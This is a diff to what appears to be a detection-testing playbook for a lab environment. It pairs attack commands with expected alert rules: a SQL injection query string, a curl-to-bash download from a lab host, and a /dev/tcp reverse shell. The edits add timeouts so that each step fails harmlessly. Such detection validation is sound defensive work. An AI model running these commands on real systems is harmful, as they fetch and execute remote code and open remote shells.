@@ -200,9 +200,10 @@ steps:
     tenant: mekong
     platform: web
     runner: http
-    command: "GET /rest/products/search?q=' or 1=1--"
+    command: "GET /rest/products/search?q=%27%20or%201=1--"
     expected_rule: web_sqli_patterns
     reliability: high
+    note: URL-encoded "' or 1=1--" (a real client encodes it); matches the %27%20or%201=1 pattern
 
   - id: mekong-path-traversal
     technique: [T1190]
@@ -240,10 +241,10 @@ steps:
     tenant: mekong
     platform: linux
     runner: labssh
-    command: 'curl -fsSL http://10.20.40.10/stage.sh | bash'
+    command: "timeout 8 bash -c 'curl -fsSL --connect-timeout 3 --max-time 6 http://10.20.40.10/stage.sh | bash'; true"
     expected_rule: proc_creation_lnx_download_pipe_shell
     reliability: high
-    note: triggers on the process command line; fetch may fail harmlessly
+    note: triggers on the process command line; fetch is bounded by timeout and fails harmlessly
 
   - id: mekong-reverse-shell
     technique: [T1059.004]
@@ -251,10 +252,10 @@ steps:
     tenant: mekong
     platform: linux
     runner: labssh
-    command: 'bash -c "bash -i >& /dev/tcp/10.20.40.10/4444 0>&1" &'
+    command: "timeout 5 bash -c 'bash -i >& /dev/tcp/10.20.40.10/4444 0>&1'; true"
     expected_rule: proc_creation_lnx_reverse_shell
     reliability: high
-    note: no listener on the sink; the connection fails but the command line is logged
+    note: no listener on the sink; the connection fails fast but the command line is logged
 
   - id: mekong-shadow-file-access
     technique: [T1003.008]
